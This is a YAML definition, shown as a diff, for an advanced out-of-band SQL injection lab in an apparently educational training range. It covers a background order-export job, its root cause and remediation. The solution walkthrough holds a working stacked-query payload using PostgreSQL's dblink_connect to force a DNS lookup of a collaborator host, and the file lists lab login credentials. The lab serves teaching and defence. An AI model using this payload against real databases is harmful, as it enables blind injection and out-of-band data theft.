@@ -1,0 +1,80 @@
+# OOB-01 — Order export: trigger a lookup
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: OOB-01
+order: 17
+title: 'Order export: trigger a lookup'
+category: oob
+difficulty: Advanced
+engine: postgres
+optional: false
+cwe:
+- CWE-89
+summary: Reach the local collaborator from a query that runs in the background.
+scenario: Customers can have their order history e-mailed as a CSV. The export runs later in a background job, so
+  neither its result, its errors nor its duration ever reach you.
+objective: Make the database perform a DNS lookup of this lab's collaborator domain <code>{collab}</code>.
+application:
+  feature: orders.export
+  feature_name: E-mailed order history export (background job)
+  route: POST /account/orders/export
+  parameter: from_date (form field)
+  query_context: String literal in an asynchronous background job
+  verbose_errors: false
+completion:
+  validator: oast_lookup
+  condition: The local collaborator logged an interaction for this lab's collaborator domain.
+  evidence: The academy polls the local collaborator for an interaction on this lab's collaborator domain.
+prerequisites:
+- Sign in as the customer below. Interactions appear under <em>Collaborator</em> in this dashboard.
+learning_objectives:
+- Recognise when only out-of-band techniques remain.
+- Use PostgreSQL's <code>dblink</code> extension to trigger a lookup.
+accounts:
+- username: casey.morgan
+  password: NexaShop!24
+  role: Customer
+  you: true
+hints:
+- The export page only ever says the e-mail is on its way.
+- <code>dblink_connect('host=… user=… password=… dbname=…')</code> resolves the host name.
+- Stacked statements work in this job.
+solution:
+  walkthrough:
+  - text: 'Sign in, open <em>Orders</em> and use <em>E-mail my order history</em>. The background job runs roughly:'
+    code: SELECT ... FROM orders o WHERE o.user_id = 42 AND o.placed_at >= '<from_date>' ORDER BY o.placed_at
+  - text: 'Submit this as the start date:'
+    code: 2024-01-01'; SELECT dblink_connect('host={collab} user=a password=a dbname=a')--
+  - text: 'Open <em>Collaborator</em> in this dashboard: a DNS lookup from the database appears within a few seconds.
+      Solved.'
+source_to_sink:
+- 'Source: from_date (form field) — sent to POST /account/orders/export.'
+- 'Feature: E-mailed order history export (background job).'
+- While this lab runs in vulnerable mode the shop dispatches to export_lookup(); otherwise the parameterised export_rows()
+  runs.
+- 'Sink: the value is concatenated into the SQL text (String literal in an asynchronous background job) and executed
+  by Database.raw() on PostgreSQL 16, as this lab''s own least-privilege account.'
+- 'Observed: The local collaborator logged an interaction for this lab''s collaborator domain.'
+root_cause: The application builds its SQL statement by inserting from_date directly into the query text, so quotes,
+  comments and keywords in the input change the statement's structure instead of being treated as data. The query
+  runs in a background job, so neither results, errors nor timing reach you; the database's dblink extension can
+  still open outbound connections.
+remediation: 'The secure version parses the date and binds it; in production, extensions such as dblink should not
+  be available to the application''s database account. Keep the SQL text fixed and pass every value as a driver
+  parameter (%s placeholders), as export_rows() does. Defence in depth: a least-privilege database account per application,
+  statement timeouts and generic error pages.'
+engine_notes: The reporting database has the <code>dblink</code> extension. Non-superusers must include a password
+  in the connection string; the host name is resolved before authentication, so the lookup still happens. All DNS
+  from the database container goes to the local collaborator; nothing leaves your machine.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the PostgreSQL 16 template,
+    creates a new least-privilege account and writes newly randomised secrets. The instance's generation number
+    goes up, so any shop session still bound to the old instance is signed out and this lab's collaborator interactions
+    are cleared. Your progress record (solved before, hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-OOB-01
+  vulnerable: nexamart.storefront.vulnerable.orders.export_lookup
+  secure: nexamart.storefront.repositories.orders.export_rows
+regression_test: tests/test_labs.py::x_oob01
